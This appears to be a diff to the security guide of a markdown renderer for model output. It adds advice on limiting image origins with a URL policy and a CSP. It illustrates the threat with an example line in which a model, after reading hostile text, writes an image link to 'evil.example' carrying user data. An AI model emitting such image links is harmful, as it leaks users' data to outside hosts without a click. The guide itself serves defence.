@@ -37,8 +37,23 @@ disclosure then becomes the embedder's responsibility.
 outside the built-in blocklist (`vscode:`, `ftp:`, `mailto:`, …) already render
 and are unaffected.
 
-**Images** keep their own allowlist: `http(s)`, `data:image/` (minus SVG, which
-is never allowed), and relative paths.
+**Images** keep their own allowlist: `http(s)`, `data:image/` (SVG included: a browser
+runs no script in an SVG loaded through `<img>`), and relative paths.
+
+**Blocking script is not enough.** Images still load from any origin, and a model that has
+read hostile text can be made to write `![](https://evil.example/?q=<user data>)`. The
+request goes out without a click. Limit the origins:
+
+```tsx
+import { createUrlPolicy } from "brookmd/react"; // new after 0.30.2
+
+const urlTransform = createUrlPolicy({ images: ["https://cdn.example.com"] }); // module scope
+```
+
+`images` defaults to your own origin. `links` is unrestricted until you set it. **Not
+covered:** `renderToString`, `unsafeHtml` (URLs hide in `srcdoc`, CSS, `<meta>`, …), the raw
+`html` given to overrides, and links and images inside Mermaid diagrams. So also send a
+CSP: `img-src 'self' data: https://cdn.example.com`.
 
 **Every rendered link carries** `target="_blank" rel="noopener noreferrer nofollow"`
 — including autolinks and the pending streaming anchor. This is a deliberate,
@@ -171,7 +186,8 @@ place to add product policy on top.
 3. Use `componentTags` / `inlineComponentTags` instead of `unsafeHtml` for
    structured model output.
 4. Never build a URL in a `decorator` or override without `safeUrl` / `wrapLink`.
-5. Use `urlTransform` for image proxying — its output is re-sanitized.
+5. Pass `urlTransform={createUrlPolicy(…)}` and send a CSP `img-src`, so that images cannot
+   carry data out. For proxying, write your own `urlTransform`; its output is re-sanitized.
 6. Gate navigation with `onLinkClick` if your product needs an interstitial.
 7. Leave `allowSchemes` empty unless you own the click handling.
 8. Wire `onBlockError` so a throwing override is reported rather than silently
